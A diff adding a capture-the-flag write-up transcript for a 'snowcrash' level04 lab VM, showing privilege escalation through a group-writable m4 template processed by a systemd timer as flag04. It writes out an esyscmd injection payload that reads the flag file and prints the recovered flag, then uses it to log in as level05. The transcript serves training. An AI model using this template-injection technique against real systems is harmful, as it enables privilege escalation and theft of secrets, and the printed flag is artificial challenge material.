@@ -1,0 +1,64 @@
+# level04 — session transcript
+# Commands and their real output as produced on the VM.
+
+level04@snowcrash:~$ id
+uid=1005(level04) gid=1007(level04) groups=1007(level04),987(babel),1001(levelgroup)
+
+level04@snowcrash:~$ cat ~/README
+In the beginning was the Word.
+
+level04@snowcrash:~$ systemctl cat babel.service babel.timer
+# /etc/systemd/system/babel.service
+[Unit]
+Description=Babel configuration generator (one-shot)
+After=network.target
+
+[Service]
+Type=oneshot
+User=flag04
+ExecStart=/opt/snowcrash/level04/babel.sh
+StandardOutput=journal
+StandardError=journal
+
+# /etc/systemd/system/babel.timer
+[Unit]
+Description=Babel configuration generator — runs every 30 seconds
+Requires=babel.service
+
+[Timer]
+OnBootSec=10s
+OnUnitActiveSec=30s
+AccuracySec=1s
+
+level04@snowcrash:~$ ls -la /var/lib/babel/ /var/lib/babel/templates/
+/var/lib/babel/:
+drwxr-xr-x 3 flag04 root   4096 Nov 18 13:53 .
+-rw-r--r-- 1 flag04 flag04 1892 Nov 19 18:33 output.conf
+-rw-r--r-- 1 flag04 flag04 1892 Nov 19 18:33 output.conf.bak
+-rw-r--r-- 1 flag04 flag04   93 Nov 19 18:33 output.conf.sha256
+drwxrwxr-x 2 root   babel  4096 Jun  9 19:03 templates
+
+/var/lib/babel/templates/:
+drwxrwxr-x 2 root babel 4096 Jun  9 19:03 .
+-rw-rw-r-- 1 root babel 5067 Nov 18 16:10 template.m4
+
+# The generator runs: `m4 "${TEMPLATE}" > "${OUTPUT_CONF}"` as flag04.
+level04@snowcrash:~$ grep -n 'm4 ' /opt/snowcrash/level04/babel.sh
+if m4 "${TEMPLATE}" > "${OUTPUT_CONF}" 2>> "${LOG_FILE}"; then
+
+# Append the esyscmd payload:
+level04@snowcrash:~$ cat >> /var/lib/babel/templates/template.m4 <<'EOF'
+esyscmd(`id; cat /home/flag04/.flag')
+EOF
+
+level04@snowcrash:~$ sleep 30
+
+# The macro expansion lands in the generated configuration:
+level04@snowcrash:~$ tail -5 /var/lib/babel/output.conf
+uid=2004(flag04) gid=2004(flag04) groups=2004(flag04),1002(flaggroup)
+ne2searoevaevoem4ov4ar8ap
+
+# Verification — accepted as level05's SSH password:
+$ ssh -p 4242 level05@<vm-ip>
+level05@snowcrash:~$ id
+uid=1006(level05) gid=1008(level05) groups=1008(level05),986(metaverse),1001(levelgroup)
